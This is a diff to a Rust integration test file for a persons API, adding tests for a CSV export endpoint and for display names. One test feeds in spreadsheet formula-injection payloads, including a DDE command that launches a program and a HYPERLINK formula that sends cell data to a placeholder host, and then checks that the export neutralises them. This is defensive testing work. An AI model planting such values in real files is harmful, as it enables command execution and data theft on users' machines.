@@ -1,10 +1,15 @@
 //! Every endpoint: success, invalid input, no credentials, no permission, and a team
 //! of someone else.
 
+use std::collections::BTreeMap;
+use std::sync::Arc;
+
 use app_core::persons::{GroupChange, MergeKind, PersonStore, person_uuid};
+use app_core::testing::FakeTeams;
 use axum::Router;
 use axum::body::Body;
 use axum::http::{Method, Request, StatusCode};
+use chrono::Utc;
 use http_body_util::BodyExt;
 use serde_json::{Value, json};
 use tower::ServiceExt;
@@ -20,7 +25,10 @@ struct Api {
 
 impl Api {
     async fn new() -> Self {
-        let setup = Setup::new().await;
+        Self::of(Setup::new().await)
+    }
+
+    fn of(setup: Setup) -> Self {
         let (app, _) = crate::routes().split_for_parts();
         Self {
             app: app.with_state(setup.context.clone()),
@@ -55,6 +63,30 @@ impl Api {
         let status = response.status();
         let body = response.into_body().collect().await.unwrap().to_bytes();
         (status, serde_json::from_slice(&body).unwrap_or_default())
+    }
+
+    /// The rows of a file by the names of its columns, read like a spreadsheet does.
+    async fn file(&self, path: &str) -> Vec<BTreeMap<String, String>> {
+        let uri = format!("/api/projects/{}/{path}", self.setup.team());
+        let request = Request::builder().uri(uri);
+        let request = request.header("authorization", &self.credentials);
+        let request = request.body(Body::empty()).unwrap();
+        let response = self.app.clone().oneshot(request).await.unwrap();
+        assert_eq!(response.status(), 200, "{path}");
+        let kind = response.headers()["content-type"].to_str().unwrap();
+        assert!(kind.starts_with("text/csv"), "{kind}");
+        let body = response.into_body().collect().await.unwrap().to_bytes();
+        let mut reader = csv::Reader::from_reader(&body[..]);
+        let names = reader.headers().unwrap().clone();
+        // The reader refuses a row with another number of cells.
+        let rows = reader.records().map(|row| {
+            let row = row.unwrap();
+            let cells = names.iter().zip(row.iter());
+            cells
+                .map(|(name, cell)| (name.to_owned(), cell.to_owned()))
+                .collect()
+        });
+        rows.collect()
     }
 
     async fn call(&self, call: Call) -> (u16, Value) {
@@ -160,6 +192,7 @@ async fn access() {
             200,
         ),
         (false, get(&format!("{person}/cohorts")), 200),
+        (false, get("persons/export"), 200),
         (
             true,
             post(
@@ -284,7 +317,7 @@ async fn access() {
                 .count()
         })
         .sum();
-    assert_eq!(documented, 19);
+    assert_eq!(documented, 21);
     api.setup.finish().await;
 }
 
@@ -379,6 +412,26 @@ async fn list_and_search() {
             "{query}"
         );
     }
+    api.setup.finish().await;
+}
+
+#[tokio::test]
+async fn persons_have_the_name_that_the_project_chose() {
+    let mut setup = Setup::new().await;
+    let mut team = setup.teams[0].clone();
+    team.settings = json!({"person_display_name_properties": ["customer", "plan"]});
+    setup.context.teams = Arc::new(FakeTeams([Arc::new(team)].into()));
+    let api = Api::of(setup);
+    let changes = vec![
+        change("one", 0, json!({"email": "a@example.com", "customer": 17})),
+        change("two", 1, json!({"customer": "", "plan": "pro"})),
+        change("three", 2, json!({"email": "c@example.com"})),
+    ];
+    api.setup.apply(changes).await;
+    let all = api.get("persons").await;
+    let mut found = names(&all);
+    found.sort_unstable();
+    assert_eq!(found, ["17", "pro", "three"]);
     api.setup.finish().await;
 }
 
@@ -1007,5 +1060,196 @@ async fn persons_by_filters_and_their_cohorts() {
             .0,
         404
     );
+
+    // As files.
+    sqlx::query("INSERT INTO property_definitions (project_id, type, name) VALUES ($1, 2, 'plan')")
+        .bind(project)
+        .execute(&setup.context.postgres)
+        .await
+        .unwrap();
+    let column = |rows: &[BTreeMap<String, String>], name: &str| -> Vec<String> {
+        let mut cells: Vec<_> = rows.iter().map(|row| row[name].clone()).collect();
+        cells.sort();
+        cells
+    };
+    let all = api.file("persons/export").await;
+    // Also the large ones, which need several pages.
+    let (large, all): (Vec<_>, Vec<_>) = all
+        .into_iter()
+        .partition(|row| row["properties.plan"] == "large");
+    let different: std::collections::HashSet<_> = large.iter().map(|row| &row["id"]).collect();
+    assert_eq!((large.len(), different.len()), (30, 30));
+    assert_eq!(column(&all, "properties.plan"), ["free", "pro", "pro"]);
+    assert_eq!(column(&all, "distinct_id"), ["a", "b", "c"]);
+    let some = api.file(&format!("persons/export?{pro}")).await;
+    assert_eq!(column(&some, "name"), ["Person a", "Person c"]);
+    let some = api
+        .file(&format!("persons/export/?{pro}&search=son%20A"))
+        .await;
+    assert_eq!(column(&some, "id"), [a.to_string()]);
+    let row = json!({"team_id": team, "cohort_id": ids[1], "version": 5, "person_id": a});
+    let insert = clickhouse.statement("INSERT INTO cohort_members FORMAT JSONEachRow");
+    insert.insert(row.to_string().into(), None).await.unwrap();
+    let cohort = format!(
+        "persons/export?properties=%5B%7B%22type%22:%22cohort%22,%22key%22:%22id%22,%22value%22:{}%7D%5D",
+        ids[1]
+    );
+    let members = api.file(&cohort).await;
+    assert_eq!(column(&members, "id"), [a.to_string()]);
+    for wrong in ["properties=x", "source=x", "source=%7B%7D&search=a"] {
+        let answer = api.call(get(&format!("persons/export?{wrong}"))).await;
+        assert_eq!(answer.0, 400, "{wrong}");
+    }
+
+    // Groups come from events.
+    let time = (Utc::now() - chrono::Duration::hours(1)).format("%Y-%m-%d %H:%M:%S");
+    let events = [("acme", ""), ("acme", "north"), ("", "")].map(|(company, region)| {
+        json!({"team_id": team, "uuid": Uuid::new_v4(), "event": "e", "distinct_id": "a",
+            "timestamp": time.to_string(), "created_at": time.to_string(), "person_id": a,
+            "person_mode": "full", "version": 1, "properties": "{}",
+            "group_0": company, "group_1": region})
+        .to_string()
+    });
+    let insert = clickhouse.statement("INSERT INTO events FORMAT JSONEachRow");
+    let insert = insert.setting("max_partitions_per_insert_block", 0);
+    insert.insert(events.join("\n").into(), None).await.unwrap();
+    sqlx::query(
+        "INSERT INTO groups (team_id, type_index, group_key, properties, created_at)
+         VALUES ($1, 0, 'acme', '{\"name\": \"Acme Inc\"}', now())",
+    )
+    .bind(team)
+    .execute(&setup.context.postgres)
+    .await
+    .unwrap();
+    let page = api.get(&format!("persons/{a}/groups")).await;
+    let mut found = names(&page);
+    found.sort_unstable();
+    assert_eq!(found, ["Acme Inc", "north"]);
+    let other = api.get(&format!("persons/{}/groups/", api.uuid("b"))).await;
+    assert_eq!(names(&other), [""; 0]);
+    api.setup.finish().await;
+}
+
+/// What a cell of a file stands for, and whether a spreadsheet would run it.
+fn read_cell(cell: &str) -> (String, bool) {
+    let starts_formula = |text: &str| {
+        let first = text.trim_start().chars().next();
+        first.is_some_and(|c| "=+-@＝＋－＠".contains(c)) || text.starts_with(['\t', '\r', '\n'])
+    };
+    match cell.strip_prefix('\'') {
+        Some(rest) if starts_formula(rest.trim_start_matches('\'')) => (rest.to_owned(), false),
+        _ => (
+            cell.to_owned(),
+            starts_formula(cell) && cell.parse::<f64>().is_err(),
+        ),
+    }
+}
+
+/// Every person once with every property, exactly as stored, and nothing that a spreadsheet
+/// runs. Pages end where memory does.
+#[tokio::test]
+async fn an_export_is_whole_exact_and_safe() {
+    let api = Api::new().await;
+    let (setup, team) = (&api.setup, api.setup.team());
+    let project = setup.teams[0].project_id;
+    let texts = [
+        "plain",
+        "",
+        "a,b;c",
+        "say \"hi\"",
+        "two\nlines",
+        "\r\nfirst",
+        "back\\slash",
+        "=1+1",
+        "=cmd|' /C calc'!A0",
+        "=HYPERLINK(\"http://x.example/?a=\"&A1,\"b\")",
+        "+49 30 1",
+        "-5+2",
+        "-5",
+        "@SUM(A1,B1)",
+        "  =1",
+        "\t=1",
+        "＝1",
+        "'quoted",
+        "'=quoted",
+        "ünï 😀",
+    ];
+    // Each text as a name, as a distinct id, in columns of its own, in the last column, and
+    // as the name of a property. Then many small persons, and some with 600 KB.
+    for (index, text) in texts.iter().enumerate() {
+        let id = if text.is_empty() { "empty" } else { text };
+        let mut set = json!({"name": text, "own": text, "own, \"2\"": [text, {"a": text}],
+            "rest": text, "null": null, "yes": true, "n": -1.5, "deep": {"list": [1, text]}});
+        set[format!("{text} key")] = json!(index);
+        setup.apply(vec![change(id, 0, set)]).await;
+    }
+    sqlx::query(
+        "INSERT INTO persons (team_id, uuid, properties, created_at)
+         SELECT $1, gen_random_uuid(), CASE WHEN n % 60 = 0
+             THEN jsonb_build_object('n', n, 'long', repeat('x,\"', 200000))
+             ELSE jsonb_build_object('n', n, 'own', '=1+' || n) END, now()
+         FROM generate_series(1, 1200) AS n",
+    )
+    .bind(team)
+    .execute(&setup.context.postgres)
+    .await
+    .unwrap();
+    let own = ["n", "name", "null", "own", "own, \"2\"", "yes", "=1+1 key"];
+    sqlx::query(
+        "INSERT INTO property_definitions (project_id, type, name)
+         SELECT $1, 2, name FROM unnest($2::text[]) AS name",
+    )
+    .bind(project)
+    .bind(own.map(str::to_owned).to_vec())
+    .execute(&setup.context.postgres)
+    .await
+    .unwrap();
+
+    let rows = api.file("persons/export").await;
+    let stored: Vec<(Uuid, Value, Vec<String>)> = sqlx::query_as(
+        "SELECT uuid, properties, ARRAY(SELECT distinct_id FROM person_distinct_ids d
+             WHERE d.team_id = $1 AND d.person_id = persons.id)
+         FROM persons WHERE team_id = $1",
+    )
+    .bind(team)
+    .fetch_all(&setup.context.postgres)
+    .await
+    .unwrap();
+    assert_eq!((rows.len(), stored.len()), (1_220, 1_220));
+    let mut by_id = BTreeMap::new();
+    for row in rows {
+        for (name, cell) in &row {
+            assert!(!read_cell(cell).1, "{name} would run: {cell:.80}");
+            assert!(!read_cell(name).1, "{name} would run");
+        }
+        by_id.insert(row["id"].clone(), row);
+    }
+    for (id, properties, ids) in stored {
+        let row = &by_id[&id.to_string()];
+        let cell = |name: &str| read_cell(&row[name]).0;
+        assert_eq!(
+            cell("distinct_id"),
+            ids.first().cloned().unwrap_or_default()
+        );
+        if let Some(name) = properties["name"].as_str().filter(|name| !name.is_empty()) {
+            assert_eq!(cell("name"), name);
+        }
+        let mut left = properties.as_object().unwrap().clone();
+        for name in own {
+            let value = left.remove(name).unwrap_or_default();
+            let expected = match value {
+                Value::Null => String::new(),
+                Value::String(text) => text,
+                other => other.to_string(),
+            };
+            assert_eq!(cell(&format!("properties.{name}")), expected, "{name}");
+        }
+        let rest = &row["other_properties"];
+        let rest: Value = match rest.is_empty() {
+            true => json!({}),
+            false => serde_json::from_str(rest).unwrap(),
+        };
+        assert_eq!(rest, Value::Object(left), "{id}");
+    }
     api.setup.finish().await;
 }
